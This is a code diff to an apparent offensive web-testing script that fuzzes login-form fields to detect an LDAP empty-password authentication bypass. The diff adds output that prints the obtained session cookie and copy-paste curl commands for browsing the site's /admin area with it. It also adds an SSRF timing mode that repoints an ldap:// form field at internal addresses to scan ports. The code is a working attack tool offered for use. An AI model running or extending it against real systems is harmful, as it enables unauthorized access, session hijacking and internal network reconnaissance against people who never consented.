@@ -33,7 +33,7 @@ Examples:
       --data 'username=a&password=b&ldapuri=ldap://FUZZ:389' -w hosts.txt
 """
 import argparse, concurrent.futures as cf, re, statistics, sys, time
-from urllib.parse import quote, urljoin
+from urllib.parse import quote, urljoin, urlparse
 
 try:
     import requests
@@ -86,13 +86,14 @@ def send(sess, args, payload):
         loc = r.headers.get("Location", "")
         reflected = payload != "" and len(payload) > 2 and payload in r.text
         return dict(payload=payload, code=r.status_code, size=len(r.content),
-                    cookie=setc, loc=loc, refl=reflected, t=dt, err="")
+                    cookie=setc, cookies_full=dict(r.cookies), loc=loc,
+                    refl=reflected, t=dt, err="")
     except requests.exceptions.Timeout:
-        return dict(payload=payload, code=0, size=0, cookie="", loc="",
-                    refl=False, t=args.timeout, err="timeout")
+        return dict(payload=payload, code=0, size=0, cookie="", cookies_full={},
+                    loc="", refl=False, t=args.timeout, err="timeout")
     except Exception as e:
-        return dict(payload=payload, code=0, size=0, cookie="", loc="",
-                    refl=False, t=time.time() - t0, err=type(e).__name__)
+        return dict(payload=payload, code=0, size=0, cookie="", cookies_full={},
+                    loc="", refl=False, t=time.time() - t0, err=type(e).__name__)
 
 def _kv(data):
     """Turn 'a=b&c=d' body string into a dict for form-encoding (keeps &-safe)."""
@@ -115,7 +116,7 @@ def run_diff(args, payloads):
               f"cookie={base['cookie'] or '-'} loc={base['loc'] or '-'} t={base['t']:.2f}s"))
     print(DIM(f"[*] fuzzing {len(payloads)} payloads on the FUZZ marker "
               f"(len tolerance +/-{args.len_tol}b)\n"))
-    hits = 0
+    hit_list = []
     with cf.ThreadPoolExecutor(max_workers=args.threads) as ex:
         for r in ex.map(lambda p: send(sess, args, p), payloads):
             reasons = []
@@ -128,15 +129,17 @@ def run_diff(args, payloads):
             if r["loc"] and r["loc"] != base["loc"]:            reasons.append(f"redirect[{r['loc']}]")
             if r["refl"]:                                        reasons.append("REFLECTED")
             if reasons:
-                hits += 1
+                r["reasons"] = reasons
+                hit_list.append(r)
                 tag = RED("[HIT]") if ("NEW-COOKIE" in " ".join(reasons) or "code" in " ".join(reasons)) else YEL("[dif]")
-                print(f"  {tag} {GRN(repr(r['payload']))}  ->  {' | '.join(reasons)}")
+                shown = repr(r["payload"]) if r["payload"] != "" else "(empty value)"
+                print(f"  {tag} {GRN(shown)}  ->  {' | '.join(reasons)}")
             elif args.show_all:
                 print(DIM(f"    [same] {r['payload']!r} code={r['code']} size={r['size']}"))
     print()
-    print(GRN(f"[+] {hits} anomaly(ies) found") if hits else
+    print(GRN(f"[+] {len(hit_list)} anomaly(ies) found") if hit_list else
           DIM("[-] no differences from baseline - server likely re-validates this field"))
-    return hits
+    return hit_list
 
 # ---- ssrf timing mode -------------------------------------------------------
 def run_ssrf(args, payloads):
@@ -150,10 +153,11 @@ def run_ssrf(args, payloads):
     print(CYN(f"[*] SSRF timing oracle - {len(rows)} targets  (fast~{fast*1000:.0f}ms)\n"))
     for r in sorted(rows, key=lambda x: x["payload"]):
         t = r["t"]
-        if r["err"] == "timeout":                      st, col = "open/hang (non-proto svc)", GRN
-        elif r["code"] in (200, 301, 302) and t < fast*3: st, col = "OPEN (spoke protocol)", GRN
-        elif t < 0.6:                                   st, col = "host up / port CLOSED (fast RST)", YEL
-        else:                                           st, col = "down / filtered (slow)", DIM
+        # status wins over timing: a 200 = the server completed the protocol = OPEN.
+        if r["err"] == "timeout":            st, col = "open/hang (non-proto svc)", GRN
+        elif r["code"] in (200, 301, 302):   st, col = "OPEN (spoke protocol)", GRN
+        elif t < 0.6:                        st, col = "host up / port CLOSED (fast RST)", YEL
+        else:                                st, col = "down / filtered (slow)", DIM
         print(f"  {col(r['payload']):<30}  {r['code']:>3}  {t:5.2f}s  {col(st)}")
     print(DIM("\n[*] OPEN=service there · CLOSED=host up port shut · filtered=no host/dropped"))
 
@@ -234,7 +238,13 @@ def wizard(args):
     # decide tamper target + fixed fields
     pw = next((n for t, n, _ in form["inputs"] if t == "password"), None)
     userf = next((n for t, n, _ in form["inputs"] if n.lower() in ("username", "user", "login", "email")), None)
-    tamper = _ask("Field to TAMPER (put FUZZ here)", pw or (form["inputs"][0][1] if form["inputs"] else "password"))
+    names = [n for _, n, _ in form["inputs"]]
+    default_tamper = pw or (names[0] if names else "password")
+    print(DIM(f"  (just press ENTER to tamper '{default_tamper}', or type another field name)"))
+    tamper = _ask(f"Which field to tamper? one of: {', '.join(names)}", default_tamper)
+    if tamper not in names:
+        print(YEL(f"  [!] '{tamper}' is not a field on this form - using '{default_tamper}' instead."))
+        tamper = default_tamper
     fixedvals = {}
     for t, n, v in form["inputs"]:
         if n == tamper: continue
@@ -252,23 +262,39 @@ def wizard(args):
     if sys.stdin.isatty(): _ask("press ENTER to run", "")
 
     args.url, args.method, args.data = form["action"], "POST", data
+    print()
     hits = run_diff(args, BUILTIN)
 
-    print(CYN("\n  [*] What it means:"))
-    if hits:
-        print(GRN("    A payload changed the server's response - most importantly a NEW-COOKIE."))
-        print("    An EMPTY password that returns a session = LDAP unauthenticated-bind bypass:")
-        print(DIM("      the server bound a valid user with no password and let you in. Grab that"))
-        print(DIM("      cookie and browse the authed area:  curl -b 'ldapsession=...' URL/admin"))
+    base_root = "{0.scheme}://{0.netloc}".format(urlparse(form["action"]))
+    print(CYN("\n  ========================= RESULT =========================\n"))
+    cookie_hit = next((h for h in hits if h.get("cookies_full")), None)
+    if cookie_hit:
+        pv = "an EMPTY value" if cookie_hit["payload"] == "" else f"'{cookie_hit['payload']}'"
+        cname, cval = next(iter(cookie_hit["cookies_full"].items()))
+        print(GRN(f"  [WIN]  tampering '{tamper}' with {pv} LOGGED YOU IN."))
+        print(      "         the server accepted it and handed back a session cookie:\n")
+        print(RED(f"           {cname}={cval}\n"))
+        print(DIM("         (valid user + empty password = LDAP unauthenticated-bind bypass)"))
+        print(CYN("\n  --> copy-paste next steps (you are now authenticated):\n"))
+        print(GRN(f"     curl -s -b '{cname}={cval}' {base_root}/admin"))
+        print(GRN(f"     curl -s -b '{cname}={cval}' {base_root}/"))
+        print(DIM(f"\n     in Burp/browser: set cookie  {cname}={cval}  then browse the site"))
+    elif hits:
+        print(GRN(f"  [DIFF] {len(hits)} response(s) differed from baseline - see the [HIT] lines above."))
+        print(DIM("         a size/redirect/reflection change can mean bypass, injection, or logic flaw."))
     else:
-        print(YEL("    No difference - the server re-validates this field here."))
-        print(DIM("    Next: try a different field, or --ssrf mode to repoint a uri field internally,"))
-        print(DIM("    or feed a real password wordlist with -w."))
+        print(YEL("  [--]  no difference - the server re-validates this field here."))
+        print(DIM("        next: tamper a different field, feed a real password list with -w,"))
+        print(DIM("        or use --ssrf to repoint a uri field at the internal network."))
     if any(SCHEME_RE.search(v or "") for _, v in suspicious):
-        print(CYN("\n  [*] Bonus: a uri/scheme field is present -> try SSRF mode to scan the internal net:"))
         f = next(n for n, v in suspicious if SCHEME_RE.search(v or ""))
-        print(DIM(f"      markdiff.py -u {form['action']} -X POST --ssrf -w hosts.txt \\\n"
-                  f"        --data '...{f}=ldap://FUZZ:389'"))
+        ssrf_data = "&".join(
+            (f"{n}=ldap://FUZZ:389" if n == f else f"{n}={fixedvals.get(n, '') or 'a'}")
+            for _, n, _ in form["inputs"])
+        print(CYN("\n  [bonus] a uri/scheme field is present - scan the internal net through it:\n"))
+        print(DIM("     printf '172.16.0.2\\n172.16.0.3\\n172.16.0.20\\n' > hosts.txt"))
+        print(GRN(f"     markdiff -u {form['action']} -X POST --ssrf -w hosts.txt --data '{ssrf_data}'"))
+    print(CYN("\n  ==========================================================\n"))
 
 # ---- cli --------------------------------------------------------------------
 def main():
